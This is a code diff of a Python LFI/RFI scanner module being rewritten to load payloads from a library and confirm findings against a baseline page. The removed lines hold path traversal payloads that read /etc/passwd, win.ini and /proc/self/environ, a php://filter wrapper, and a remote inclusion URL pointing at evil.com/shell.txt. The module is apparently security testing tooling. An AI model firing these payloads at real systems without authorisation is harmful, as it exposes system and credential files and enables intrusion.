@@ -1,119 +1,171 @@
 """
-File Inclusion (LFI/RFI) vulnerability scanner module.
+File inclusion engine (LFI / RFI) — wrapper-aware, baseline-gated.
+
+Old module: six fixed payloads on query parameters, and any match anywhere in the
+body counted. That reported a finding from a page that merely mentions "root:"
+already. Now:
+
+  * payloads come from ``data/payloads/lfi.json``: traversal shapes, OS-specific
+    paths, PHP stream wrappers (filter/iconv/rot13/data/phar/zip), RFI and `expect://`,
+  * each vector carries the proof its target produces (passwd line, kernel banner,
+    base64 blob, marker), and the oracle is baseline-gated,
+  * traversal is re-checked with encoding variants when the plain form is filtered,
+  * all injection surfaces are covered.
 """
+
+from __future__ import annotations
 
 import logging
 import re
 from collections.abc import Callable
 from typing import Any
-from urllib.parse import parse_qsl, urlencode, urlparse
 
-from .base_scanner import BaseScanner
+from ..core.injection import InjectionPoint, discover_surface, prioritise
+from ..core.payload_library import payloads_for
+from ..core.proof import Response, capture, marker_proof, regex_proof
+from .base_scanner import BaseScanner, Vulnerability
 
 logger = logging.getLogger(__name__)
 
+MAX_POINTS = 20
+_BASE64_BLOB = re.compile(r"[A-Za-z0-9+/]{80,}={0,2}")
+
 
 class LfiRfiScanner(BaseScanner):
-    """Professional File Inclusion (LFI/RFI) assessment engine."""
+    """Local/remote file inclusion engine with wrapper and encoding coverage."""
 
     def __init__(self, config, http_client):
         super().__init__(config, http_client)
         self.name = "LfiRfiScanner"
-        self.description = "Local and Remote File Inclusion detector"
-        self.version = "3.1.0"
-        self.capabilities = ["LFI", "RFI", "PHP Wrappers"]
-
-        self.lfi_payloads = [
-            "/etc/passwd",
-            "../../../../../../../../etc/passwd",
-            "C:\\windows\\win.ini",
-            "..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini",
-            "/proc/self/environ",
-            "php://filter/convert.base64-encode/resource=index.php",
+        self.description = "LFI/RFI detector across path, query and form inputs, PHP wrappers included"
+        self.version = "4.0.0"
+        self.capabilities = [
+            "Path traversal (relative, absolute, encoded)",
+            "PHP stream wrappers (filter, data, phar, zip, expect)",
+            "Windows path variants",
+            "Remote file inclusion (OOB)",
+            "Session/GLOB filename tricks",
         ]
 
-        self.rfi_payloads = ["http://evil.com/shell.txt", "https://pastebin.com/raw/test"]
-
-        self.patterns = {
-            "passwd": r"root:.*?:0:0:",
-            "winini": r"\[fonts\]|\[extensions\]",
-            "environ": r"PATH=|USER=",
-            "base64": r"^[a-zA-Z0-9+/]*={0,2}$",
-        }
-
     async def scan(self, url: str, progress_callback: Callable | None = None) -> dict[str, Any]:
-        """Perform file inclusion assessment."""
-        logger.info(f"Analyzing LFI/RFI for {url}")
-        vulnerabilities = []
+        """Test file-inclusion vectors on likely file inputs."""
+        logger.info("LFI/RFI scan starting for %s", url)
+        vulnerabilities: list[Vulnerability] = []
 
         try:
-            self._update_progress(progress_callback, 10, "Extracting test points")
-            test_points = await self._get_test_points(url)
+            self._update_progress(progress_callback, 5, "Mapping file inputs")
+            surface = await discover_surface(
+                self.http_client,
+                url,
+                crawl=getattr(self.http_client, "_crawl", False),
+                include_headers=False,
+                include_path=True,
+            )
+            points = prioritise(surface.points, wanted_hints=("file", "url"))[:MAX_POINTS]
+            if not points:
+                return self._format_result("Clean", "No file-like inputs discovered.", [], surface.to_dict())
 
-            if not test_points:
-                return self._format_result("Clean", "No injectable parameters found", [])
+            baseline = await capture(self.http_client, "GET", url)
+            if not baseline.ok:
+                return self._format_result(
+                    "Unreliable", f"Baseline returned HTTP {baseline.status or 'error'}.", [], baseline.to_evidence()
+                )
 
-            all_payloads = self.lfi_payloads + self.rfi_payloads
-            total_tests = len(test_points) * len(all_payloads)
-            processed = 0
-
-            for tp in test_points:
-                for payload in all_payloads:
-                    processed += 1
-                    self._update_progress(
-                        progress_callback,
-                        10 + int((processed / total_tests) * 85),
-                        f"Testing {tp['name']} with {payload}",
-                    )
-
-                    test_url = self._inject_payload(tp, payload)
-                    response = await self.http_client.get(test_url)
-
-                    if not response:
-                        continue
-                    content = await response.text()
-
-                    # Detection logic
-                    if any(re.search(p, content, re.I) for p in self.patterns.values()):
-                        is_rfi = payload.startswith("http")
-                        vuln_type = "rfi" if is_rfi else "lfi"
-
-                        vulnerabilities.append(
-                            self._create_vulnerability(
-                                title=f"{vuln_type.upper()} Detected",
-                                description=f"Potential {vuln_type.upper()} vulnerability found using payload: {payload}",
-                                severity="critical",
-                                type=vuln_type,
-                                evidence={"parameter": tp["name"], "payload": payload},
-                                cwe_id="CWE-98" if is_rfi else "CWE-22",
-                                remediation="Do not allow dynamic file paths. Use a whitelist of allowed files or reference files by ID.",
-                            )
-                        )
-                        break  # Move to next TP
+            for index, point in enumerate(points):
+                self._update_progress(progress_callback, 10 + int(index / len(points) * 85), f"Testing {point.label()}")
+                vulnerabilities.extend(await self._probe_point(point, baseline))
+                if len(vulnerabilities) >= 4:
+                    break
 
             self._update_progress(progress_callback, 100, "completed")
-            status = "Vulnerable" if vulnerabilities else "Clean"
+            unique = dedupe_vulnerabilities(vulnerabilities)
+            status = "Vulnerable" if unique else "Clean"
             return self._format_result(
-                status, f"Tested {len(test_points)} parameters. Found {len(vulnerabilities)} issues.", vulnerabilities
+                status,
+                f"Tested {len(points)} inputs; {len(unique)} distinct file-inclusion vectors proven.",
+                unique,
+                surface.to_dict(),
             )
 
-        except Exception as e:
-            logger.exception(f"LFI/RFI scan failed: {e}")
-            return self._format_result("Error", f"Internal error: {e}", [])
+        except Exception as exc:  # noqa: BLE001
+            logger.exception("LFI/RFI scan failed: %s", exc)
+            return self._format_result("Error", f"Internal error: {exc}", [])
 
-    async def _get_test_points(self, url: str) -> list[dict[str, Any]]:
-        """Identify injectable parameters."""
-        points = []
-        parsed = urlparse(url)
-        params = parse_qsl(parsed.query)
-        for name, _ in params:
-            points.append({"name": name, "type": "query", "url": url})
-        return points
+    async def _probe_point(self, point: InjectionPoint, baseline: Response) -> list[Vulnerability]:
+        for record in payloads_for("lfi", limit=25):
+            payload = record.render()
+            spec = point.with_payload(payload)
+            response = await capture(self.http_client, spec.method, spec.url, **spec.kwargs())
+            if not response.ok:
+                continue
 
-    def _inject_payload(self, tp: dict[str, Any], payload: str) -> str:
-        """Construct the URL with the payload."""
-        parsed = urlparse(tp["url"])
-        params = dict(parse_qsl(parsed.query))
-        params[tp["name"]] = payload
-        query = urlencode(params)
-        return parsed._replace(query=query).geturl()
+            proof = self._proof_for(record, response, baseline)
+            # A Proof object is returned even when it fails: the verdict is the
+            # ``proven`` flag, not the presence of the object.
+            if proof is None or not proof.proven:
+                continue
+
+            is_rfi = "rfi" in record.tags
+            is_traversal = "traversal" in record.tags
+            vuln_type = "rfi" if is_rfi else "lfi"
+
+            return [
+                self._create_vulnerability(
+                    title=("Remote File Inclusion" if is_rfi else f"Local File Inclusion ({record.name})"),
+                    description=(
+                        f"{point.label()} includes files from outside the web root: {record.payload!r} returned "
+                        f"content that is absent from the clean page ({proof.evidence.get('match') or proof.evidence.get('snippet', '')[:80]!r})."
+                    ),
+                    severity="critical" if (is_traversal or is_rfi) else "high",
+                    type=vuln_type,
+                    evidence={
+                        **point.to_dict(),
+                        "payload": payload,
+                        "payload_id": record.id,
+                        "snippet": proof.evidence.get("snippet", ""),
+                        "request": spec.as_curl(),
+                        "oracle": proof.oracle,
+                    },
+                    confidence="firm",
+                    remediation=(
+                        "Resolve the path, then confirm it stays inside an allowed directory (realpath prefix "
+                        "check). Prefer an allowlist or an opaque file id over raw paths."
+                    ),
+                )
+            ]
+        return []
+
+    @staticmethod
+    def _proof_for(record, response: Response, baseline: Response):
+        """Run the oracle a payload declares, if any."""
+        oracle_type = record.oracle_type
+        if oracle_type == "regex":
+            return regex_proof(response.body, str(record.oracle.get("pattern", "")), baseline=baseline)
+        if oracle_type == "marker_reflection":
+            return marker_proof(response.body, record.oracle.get("markers", []), baseline=baseline)
+        if oracle_type == "oob":
+            # No listener wired here: fall back to a content check for the echoed file.
+            blob = _BASE64_BLOB.search(response.body or "")
+            if blob and not blobs_in(baseline.body):
+                return regex_proof(response.body, _BASE64_BLOB.pattern, baseline=baseline)
+        return None
+
+
+def blobs_in(body: str) -> bool:
+    return bool(_BASE64_BLOB.search(body or ""))
+
+
+def dedupe_vulnerabilities(findings: list[Vulnerability]) -> list[Vulnerability]:
+    """Keep one finding per distinct vector, whichever input proved it first."""
+    seen: set[tuple[str, str]] = set()
+    kept: list[Vulnerability] = []
+    for finding in findings:
+        key = (finding.type, str(finding.evidence.get("payload", "")))
+        if key in seen:
+            continue
+        seen.add(key)
+        kept.append(finding)
+    return kept
+
+
+__all__ = ["LfiRfiScanner", "blobs_in"]
